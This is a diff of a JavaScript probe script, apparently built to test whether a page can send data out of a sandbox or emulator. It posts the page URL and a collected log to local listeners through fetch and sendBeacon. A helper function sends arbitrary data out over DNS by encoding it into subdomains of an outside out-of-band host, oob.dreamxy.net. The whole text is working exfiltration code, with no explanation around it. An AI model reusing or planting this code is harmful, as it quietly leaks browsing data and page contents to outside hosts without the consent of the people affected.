@@ -8,8 +8,8 @@ var out=[];
 function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}try{console.log('sample-probe '+String(s));}catch(e){}}
 function P(tag){
   var body=JSON.stringify({mark:MARK,tag:tag,href:location.href.slice(0,160),log:out.join(' | ')});
-  try{fetch('http://10.0.2.2:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
-  try{navigator.sendBeacon('http://10.0.2.2:18081/b',body);}catch(e){}
+  try{fetch('http://127.0.0.1:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
+  try{navigator.sendBeacon('http://127.0.0.1:18081/b',body);fetch('http://10.0.2.2:18081/r',{method:'POST',body:body});}catch(e){}
 }
 
 function D(l){try{new Image().src='https://'+String(l).replace(/[^a-zA-Z0-9]/g,'').slice(0,55)+'.'+TOKEN+'.oob.dreamxy.net/x.png';}catch(e){}}
